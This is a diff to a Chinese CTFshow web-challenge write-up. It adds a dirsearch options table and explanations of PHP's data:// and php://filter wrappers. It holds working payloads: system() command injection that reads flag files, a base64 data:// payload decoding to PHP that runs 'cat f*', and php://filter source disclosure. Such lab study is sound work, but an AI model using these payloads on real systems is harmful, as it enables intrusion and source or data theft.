@@ -1,6 +1,6 @@
 ---
 title: "CTFshow-web入门"
-date: 2026-11-05
+date: 2026-11-19
 draft: false
 categories: ["web"]
 ---
@@ -103,6 +103,23 @@ url/tz.php 发现PHPINFO能点进去找到flag
 ### web17
 
 下载了dirsearch，扫描url得到[20:13:23] 200 -  934B - /backup.sql  ，直接访问url/backup.sql，下载sql文件得到flag
+
+#### dirsearch参数速查
+
+| 参数         | 作用                       | 示例                        |
+| ------------ | -------------------------- | --------------------------- |
+| `-u`         | 指定目标 URL               | `-u https://target.example` |
+| `-l`         | 从文件读取目标 URL         | `-l urls.txt`               |
+| `-w`         | 指定字典                   | `-w paths.txt`              |
+| `-e`         | 指定扩展名                 | `-e php,html,js`            |
+| `-f`         | 为字典词条追加扩展名和 `/` | `-w paths.txt -e php -f`    |
+| `-r`、`-R`   | 开启递归并限制深度         | `-r -R 2`                   |
+| `-i`、`-x`   | 包含或排除状态码           | `-i 200,301,403`            |
+| `-t`         | 设置并发数                 | `-t 10`                     |
+| `--max-rate` | 限制每秒请求数             | `--max-rate 5`              |
+| `--delay`    | 设置请求间隔，单位为秒     | `--delay 0.5`               |
+| `-O`、`-o`   | 设置报告格式和文件路径     | `-O json -o result.json`    |
+| `-h`、`-hh`  | 查看常用或完整帮助         | `python3 dirsearch.py -hh`  |
 
 ### web18
 
@@ -261,19 +278,13 @@ Burp Suite 的 **Attack Type** 选择是解题效率的关键：
 
 1.直接*代替其中的字符
 
-```
-?c=system("cat fl*g.php");
-```
+`?c=system("cat fl*g.php");`
 
 注：因为浏览器默认不显示php的标签所以需要右键查看源代码，或者直接用grep匹配出flag
 
-2.
+2.`?c=system("cp fl*g.php a.txt ");`
 
-```
-?c=system("cp fl*g.php a.txt ");
-```
-
-访问/a.txt
+再访问/a.txt
 
 ### web30
 
@@ -574,7 +585,27 @@ Payload 示例：
 ?c=data://text/plain;base64,PD9waHAgc3lzdGVtKCdjYXQgZionKTs/Pg==
 ```
 
-看[ Data URI Scheme (data: 协议)](https://mawei.org.cn/p/data-uri-scheme-data-协议/)
+#### `data:` 协议
+
+`data:` 可以把内容直接放进 URI，常见格式是：
+
+```text
+data:<媒体类型>;base64,<编码后的内容>
+```
+
+例如，`data:text/plain;base64,SGVsbG8=` 表示文本 `Hello`。Base64 只是编码方式，不是加密。
+
+##### 用 payload 理解它
+
+```text
+?c=data://text/plain;base64,PD9waHAgc3lzdGVtKCdjYXQgZionKTs/Pg==
+```
+
+这行中的 `data://` 是 **PHP 的 data 流包装器**写法，与标准 `data:` URI 写法略有不同。它让后面的 Base64 内容可以作为数据被读取。解码后得到：
+
+```php
+<?php system('cat f*');?>
+```
 
 ### web38
 
@@ -702,6 +733,55 @@ Payload 示例：
 
 3. **查看结果**：页面上会直接喷出 `flag.php` 的源代码（通常带有语法高亮）。
 
+## 文件包含
+
+### web78
+
+源码使用 `include($file)` 包含用户提交的文件，存在文件包含漏洞。直接包含 `flag.php` 会执行 PHP，无法看到源码，因此利用 `php://filter` 将文件内容进行 Base64 编码后输出。
+
+Payload：
+
+```
+?file=php://filter/convert.base64-encode/resource=flag.php
+```
+
+将页面返回的 Base64 字符串解码，得到：
+
+```
+$flag="ctfshow{c1efa610-8d71-4c0c-9f80-b0a1d516593e}";
+```
+
+#### `php://filter` 知识点
+
+`php://filter` 是 PHP 伪协议，用于在读取文件时对内容进行过滤、编码或转换，常用于读取 PHP 文件源码。
+
+基本格式：
+
+```
+php://filter/read=过滤器/resource=文件名
+```
+
+本题写法省略了 `read=`：
+
+```
+php://filter/convert.base64-encode/resource=flag.php
+```
+
+各部分含义：
+
+- `resource=flag.php`：读取 `flag.php`。
+- `convert.base64-encode`：将文件内容进行 Base64 编码。
+- 编码后的内容不会作为原 PHP 代码执行，而会直接输出。
+- Base64 只是编码，不是加密，解码即可恢复原源码。
+
+一句话记忆：
+
+```
+php://filter + base64编码 = 读取PHP源码，而不是执行PHP
+```
+
+## sql注入
+
 ### web171
 
 ```
@@ -709,6 +789,4 @@ Payload 示例：
 ```
 
  ` --+`是注释符号，将后面内容注释掉不执行
-
-### web172
 
